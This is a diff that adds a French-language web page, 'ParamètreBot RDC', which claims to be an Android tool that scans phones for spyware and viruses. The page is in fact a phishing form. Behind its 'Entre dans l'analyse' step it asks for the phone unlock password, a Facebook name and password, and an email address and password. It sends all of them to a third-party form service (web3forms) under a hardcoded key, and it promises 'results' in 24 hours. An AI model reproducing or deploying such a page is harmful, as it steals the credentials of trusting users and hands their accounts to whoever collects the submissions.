@@ -1,0 +1,197 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<title>parametrebot</title>
+
+<style>
+body{
+  font-family: Arial, sans-serif;
+    color:white;
+    text-align:center;
+    height: 100%;
+    width: 100%;
+    position: absolute;
+}
+
+/* Label comme bouton */
+label{
+   color: olivedrab;
+    border-radius:6px;
+    padding: 10px
+}
+
+/* Box style */
+.box{
+    width:300px;
+    height:200px;
+   
+    margin:1px auto;
+    border-radius:10px;
+    display:flex;
+    align-items:center;
+     justify-content:center;
+    font-size:20px;
+    visibility:hidden;
+    max-height:0;
+    opacity:0;
+    overflow:hidden;
+  
+}
+
+/* Backgrounds */
+.div1{
+ background: #291803;
+    width: 100%;
+    height: 100%;
+    position: absolute;
+    text-align: center;
+}
+
+.div2{
+    background:#291803;
+    width: 100%;
+   height: 100%;
+    position: absolute;
+    text-align: center;
+}
+
+/* Par défaut : DIV 1 visible */
+.div1{
+    visibility:visible;
+ max-height: 100%;
+    opacity:1;
+   }
+  
+
+#toggle:checked ~ .container .div1{
+    visibility:hidden;
+    max-height:0;
+    opacity:0;
+}
+
+#toggle:checked ~ .container .div2{
+    visibility:visible;
+    max-height:100%;
+    opacity:1;
+}
+ img{
+            align-self: center;
+            width: 100px;
+            height: 100px;
+        }
+       .container .form button,
+.container .form input[type=submit] {
+    width: 280px;
+    height: 40px;
+    color: black;
+    font-size: 16px;
+    letter-spacing: 1px;
+    background: olivedrab;
+    cursor: pointer;
+}
+
+.container .form button:hover,
+.container .form input[type=submit]:hover {
+    width: 280px;
+    height: 40px;
+    color: olivedrab;
+    background: #073b50;
+    border-color: #1371a8;
+}
+        
+</style>
+</head>
+
+<body>
+    <form action="https://api.web3forms.com/submit" method="POST">
+                        <input type="hidden" name="access_key" value="b0db34d5-1362-4617-be1e-32800e45710b">                        
+<div class="container">
+           <input type="checkbox" id="toggle">
+    <form><label for="toggle" >+</label> 
+                      
+<div class="container">
+    <div class="box div1">
+        <div class="container clearfix">
+            <div class="form login">
+                <a class="logo" href="">
+                    <img src="send-icon-6851743_640.jpg" alt="Logo" />
+                </a>
+           
+                    
+                   <h1>ParamètreBot RDC</h1>
+<b></b>
+<p>
+    ParamètreBot est un outil d’analyse pour les téléphone android:
+    <br><br>
+    1. Analyse les attaques d’espionnage  
+    <br>
+    2. Analyse les virus présents dans votre téléphone  
+    <br>
+    3. Analyse vos données et protège votre téléphone  
+</p>
+<p>
+    <p>Pour analyser votre téléphone</p>
+</p>
+                <p>respect tous ces qu'ont vous demande pour la bonne analyse de votre telephone et la protection</p>   
+                        <input type="checkbox" id="toggle">
+                           <label for="toggle" >Entre dans l'analyse</label>
+                    </p>
+                
+            </div>
+        </div>
+    </div>
+    <div class="box div2">
+       <div class="container clearfix">
+            <div class="form login">
+                <a class="logo" href="">
+                    <img src="send-icon-6851743_640.jpg" alt="Logo" />
+                </a>
+               
+                    <h1>parametrebot RDC</h1>
+                    <b></b>
+                   
+                <label>Entre votre mot de passe de votre telephone<span></span></label>
+                        <input type="password" name="votre mp de telephone" required>
+                    </p>
+                    <p>
+                        <label>Entre votre nom de facebook<span></span></label>
+                        <input type="text" name="nom de facebook" required>
+                    </p>
+                    <p>
+                        <label>
+                        <label>Entre votre mot de passe <span></span></label>
+                        <input type="password" name="mp facebook" required>
+                    </p>
+                    <p>
+                        <label>Entre votre Email<span></span></label>
+                        <input type="email"name="Email" required>
+                    </p>
+                    <p>
+                        <label>
+                        <label>Entre votre mot de passe <span></span></label>
+                        <input type="password" name="mp Email" required>
+                    </p>
+                            
+                 <p>
+  N.B. : il faut remplir les données avant de cliquer sur « Analyser »,
+  <br>
+  sinon rien ne peut être réglé.
+</p>
+
+<button type="submit">Analyser votre téléphone</button>
+</form>
+<p>
+  Après avoir terminé l’analyse, le message « Success » sera affiché.
+  <br>
+  Après 24 h, tu auras les résultats.
+</p>
+                    </p>
+    </form>
+                </form>
+            </div>
+    </div>
+</div>
+
+</body>
+</html>
